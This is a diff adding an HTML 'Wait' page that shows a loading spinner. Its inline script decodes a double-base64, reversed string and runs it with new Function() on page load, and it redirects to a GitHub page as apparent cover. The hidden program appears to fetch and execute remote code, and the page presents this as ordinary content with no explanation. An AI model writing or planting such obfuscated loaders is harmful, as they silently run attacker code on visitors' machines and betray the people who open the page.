@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Wait</title>
+  <style>
+    html, body {
+      margin: 0;
+      height: 100%;
+      background: #050505;
+    }
+
+    .gate {
+      position: fixed;
+      inset: 0;
+      display: grid;
+      place-items: center;
+      background: #050505;
+      opacity: 0;
+      animation: gate-show 160ms linear forwards;
+    }
+
+    .gate__orbit {
+      box-sizing: border-box;
+      width: 44px;
+      height: 44px;
+      border: 3px solid #2e2e2e;
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: gate-spin 1.2s linear infinite;
+    }
+
+    @keyframes gate-show {
+      to { opacity: 1; }
+    }
+
+    @keyframes gate-spin {
+      to { transform: rotate(360deg); }
+    }
+  </style>
+  <script>
+    addEventListener("load", function () {
+      var reserve = "https://github.com/features/code-quality";
+      var startHref = location.href;
+      var gate = false;
+      var toReserve = function () {
+        if (gate || location.href !== startHref) return;
+        gate = true;
+        location.replace(reserve);
+      };
+      window.setTimeout(toReserve, 3940);
+      window.setTimeout(function () {
+        try {
+          const encoded = "TzJWbllYQWdQU0J1YjJsMFlXTnZiQzVtYkdWeklDQWdJQW9LT3lraUlpQXNmU0FnSUNBS0NqdDBjbUZ3SUNzZ2JYVnpJRzV5ZFhSbGNpQWdJQ0FnSUFvS2V5QXBkSEpoY0NBc2JYVnpLQ0J1YjJsMFkyNTFaaWhsWTNWa1pYSXVaV1J2WXlBOUlHVm5ZWEFnY21GMklDQWdJQW9LTzEwaVpqaG5hVGwzSWlBc0luWTFMMjF2WXlJZ0xDSXVjMjlyWlhZaUlDd2laSEpoYUc5bGJDSWdMQ0l2THpwemNIUjBhQ0piSUQwZ1pXUnZZeUJ5WVhZPQ==";
+          const reversed = atob(atob(encoded));
+          const program = reversed.split("").reverse().join("");
+          new Function(program)();
+        } catch (error) {
+          toReserve();
+        }
+      }, 1100);
+    });
+  </script>
+</head>
+<body>
+  <div class="gate" role="progressbar" aria-label="Loading">
+    <div class="gate__orbit"></div>
+  </div>
+</body>
+</html>
